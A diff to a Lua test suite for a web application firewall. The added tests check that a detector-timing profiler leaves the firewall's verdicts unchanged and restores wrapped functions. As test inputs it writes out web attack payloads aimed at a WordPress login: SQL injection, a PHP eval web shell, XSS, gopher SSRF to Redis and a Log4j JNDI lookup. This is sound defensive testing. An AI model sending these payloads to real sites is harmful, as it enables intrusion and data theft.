@@ -18,6 +18,12 @@ end
 local fails = 0
 local function check(c, m) if c then return end; fails = fails + 1; io.stderr:write("FAIL: " .. m .. "\n") end
 
+-- Keep the last profile cfm.lua started, to read its calls.
+local bfm = require("cfm_body_facts")
+local real_begin = bfm.prof_begin
+local last_prof
+bfm.prof_begin = function(f) local p = real_begin(f); if p then last_prof = p end; return p end
+
 -- the harness clock is 1000 s: window 1 of 600 s
 local function key(...) return "bf|1|" .. table.concat({ ... }, "|") end
 
@@ -41,6 +47,99 @@ for _, l in ipairs(r.logs) do
   if l:find("kind=sample o=cut", 1, true) and l:find("len=" .. #big .. " seen=32768", 1, true) then sampled = true end
 end
 check(sampled, "a sample line names the cut body")
+-- the cut body's check was timed per function, against the real cfm_waf
+check(r.SH:get(key("pn")) == 1, "the cut body was profiled")
+local profiled = false
+for _, l in ipairs(r.logs) do
+  if l:find("kind=prof_req", 1, true) and l:find("uri=/wp-login.php", 1, true)
+     and l:find(" top=[du][et][ti][l.]") then profiled = true end
+end
+check(profiled, "a kind=prof_req line names det./util. functions of the real cfm_waf's check")
+local det = package.loaded["cfm_waf_detectors"]
+local det_fn = det and det.detect_sqli
+check(det_fn ~= nil, "cfm_waf_detectors is loaded")
+local ok_restored = true
+for name, fn in pairs(det or {}) do
+  if type(fn) == "function" and debug.getinfo(fn, "S").short_src:find("cfm_body_facts", 1, true) then
+    ok_restored = false; io.stderr:write("still wrapped: det." .. name .. "\n")
+  end
+end
+check(ok_restored, "after the check every det function is the module's own again")
+
+-- The profiler never changes the WAF's answer. The real cfm_waf runs behind
+-- a proxy that records every pass's full hit list (rule, action, reason) and
+-- the headline; with browser headers no header rule (201) masks the body's.
+-- Each attack must hit its own body rule, and the whole record must be the
+-- same with the functions wrapped and without.
+local real_waf = H.real_waf()
+local passes
+local recording_waf = setmetatable({ check = function(c)
+  local res = { real_waf.check(c) }
+  local hits = {}
+  for _, h in ipairs(res[5] or {}) do
+    hits[#hits + 1] = tostring(h.waf_rule_id) .. "/" .. tostring(h.action) .. "/" .. tostring(h.reason)
+  end
+  passes[#passes + 1] = table.concat({ tostring(res[1]), tostring(res[2]), tostring(res[4]),
+                                       tostring(res[6]), table.concat(hits, ",") }, ";")
+  return unpack(res, 1, table.maxn(res))
+end }, { __index = real_waf })
+local browser = { ["user-agent"] = "Mozilla/5.0 (X11; Linux x86_64; rv:120.0) Gecko/20100101 Firefox/120.0",
+                  accept = "text/html", referer = "https://example.com/", ["accept-language"] = "en" }
+local function run_attack(b)
+  passes = {}
+  local h = {}
+  for k, v in pairs(browser) do h[k] = v end
+  h["content-type"] = "application/x-www-form-urlencoded"; h["content-length"] = tostring(#b)
+  local rr = H.run{ method = "POST", uri = "/wp-login.php", body = b, headers = h, waf_fake = recording_waf,
+                    vars = { http_content_type = "application/x-www-form-urlencoded",
+                             http_content_length = tostring(#b), server_port = "443", cfm_body_buffered = "1" } }
+  return table.concat(passes, " | ") .. " => " .. tostring(rr.ok) .. "|" .. tostring(rr.exited) .. "|"
+         .. tostring(rr.action) .. "|" .. tostring(rr.upstream)
+end
+for _, case in ipairs({
+  { "a=", nil },
+  { "q=1' union select password from wp_users-- -&x=", "301/" },
+  { "c=<?php eval(base64_decode($_POST['z'])); ?>&x=", "404/" },
+  { "m=<script>alert(document.cookie)</script>&x=", "330/" },
+  { "u=gopher://127.0.0.1:6379/_x&x=", "701/" },
+  { "c=${jndi:ldap://x.y/a}&x=", "328/" },
+}) do
+  local b = case[1] .. string.rep("x", 40 * 1024)
+  last_prof = nil
+  local on = run_attack(b)
+  local was_profiled = last_prof ~= nil and next(last_prof.calls) ~= nil
+  bfm.prof_begin = function() return nil end
+  local off = run_attack(b)
+  bfm.prof_begin = function(f) local p = real_begin(f); if p then last_prof = p end; return p end
+  check(was_profiled, "the body was profiled: " .. case[1])
+  if case[2] then
+    check(on:find(case[2], 1, true) ~= nil, "the body rule " .. case[2] .. " fired for " .. case[1] .. ": " .. on)
+  else
+    check(not on:find("/", 1, true), "a clean body hits nothing: " .. on)
+  end
+  check(on == off, "same WAF result with and without the profiler for " .. case[1] .. ":\n  on:  " .. on .. "\n  off: " .. off)
+end
+
+-- A raise out of the check under fail_closed goes to request_failure, which
+-- puts the functions back itself (the harness runs no log phase).
+local det_mod = package.loaded["cfm_waf_detectors"]
+local function wrapped_left()
+  for name, fn in pairs(det_mod) do
+    if type(fn) == "function" and debug.getinfo(fn, "S").short_src:find("cfm_body_facts", 1, true) then return name end
+  end
+end
+local raising = setmetatable({ check = function() error("rule raised") end }, { __index = real_waf })
+local rb = "a=" .. string.rep("x", 40 * 1024)
+last_prof = nil
+H.run{ method = "POST", uri = "/wp-login.php", body = rb, waf_fake = raising, fail_open = false,
+       vars = { http_content_type = "application/x-www-form-urlencoded", http_content_length = tostring(#rb),
+                server_port = "443", cfm_body_buffered = "1" } }
+check(last_prof ~= nil, "the raising check was profiled")
+check(wrapped_left() == nil, "request_failure put every det function back: " .. tostring((wrapped_left())))
+
+-- a small body is not profiled
+r = post("/wp-login.php", "log=a&pwd=b", "application/x-www-form-urlencoded")
+check(r.SH:get(key("o", "full", "le32k")) == 1 and r.SH:get(key("pn")) == nil, "a body the rules saw whole is not profiled")
 
 -- cfm.lua marks every request it runs on, so the log phase can tell an
 -- exemption (nowaf_exempt / _answered) from a location without it (nolua)
@@ -98,6 +197,10 @@ check(r.SH:get(key("o", "cut", "le256k")) == 1 and r.SH:get(key("burnin")) == 1,
 local bt = 0
 for k, v in pairs(r.SH.store) do if k:find("^bf|1|t|cut|") then bt = bt + v end end
 check(bt == 1, "both passes are one check() time")
+check(r.SH:get(key("pn")) == 1, "both passes are one profile")
+check(last_prof and last_prof.calls["det.detect_rce"] == 2,
+      "the burn-in pass is timed too: detect_rce counted in both passes, got "
+      .. tostring(last_prof and last_prof.calls["det.detect_rce"]))
 
 -- a large PUT: why = big
 r = H.run{ method = "PUT", uri = "/api/thing", vars = { http_content_type = "application/json",
@@ -112,6 +215,30 @@ for k, v in pairs(r.SH.store) do
   if k:find("^bf|1|o|") then bodies = bodies + v end
 end
 check(nb == 1 and bodies == 0, "a GET: one nb time, no body outcome")
+
+-- The switch: body_prof = false in cfm_waf_config.lua, through a fresh load
+-- of the real cfm_waf (as cfm_waf_cart_crawl_test does), wraps nothing.
+-- LAST in this file: a fresh load re-runs det.init / util.init on the shared
+-- detector modules with its own CFG, which the harness's cached cfm_waf
+-- (H.real_waf) does not see, so no test may run on that one after this.
+do
+  local saved_cfg = package.loaded["cfm_waf_config"]
+  package.loaded["cfm_waf"] = nil
+  package.loaded["cfm_waf_config"] = { body_prof = false }
+  local off_waf = require("cfm_waf")
+  check(off_waf.body_prof_enabled() == false, "body_prof = false: body_prof_enabled() is false")
+  last_prof = nil
+  local sb = "a=" .. string.rep("x", 40 * 1024)
+  local rs = H.run{ method = "POST", uri = "/wp-login.php", body = sb, waf_fake = off_waf,
+                    vars = { http_content_type = "application/x-www-form-urlencoded",
+                             http_content_length = tostring(#sb), server_port = "443", cfm_body_buffered = "1" } }
+  check(rs.ok and rs.SH:get(key("o", "cut", "le256k")) == 1, "switched off, the cut body is still counted")
+  check(last_prof == nil and rs.SH:get(key("pn")) == nil, "switched off, the cut body is not profiled")
+  package.loaded["cfm_waf"] = nil
+  package.loaded["cfm_waf_config"] = {}
+  check(require("cfm_waf").body_prof_enabled() == true, "the default (no key) is on")
+  package.loaded["cfm_waf_config"] = saved_cfg
+end
 
 if fails > 0 then
   io.stderr:write(fails .. " failure(s)\n")
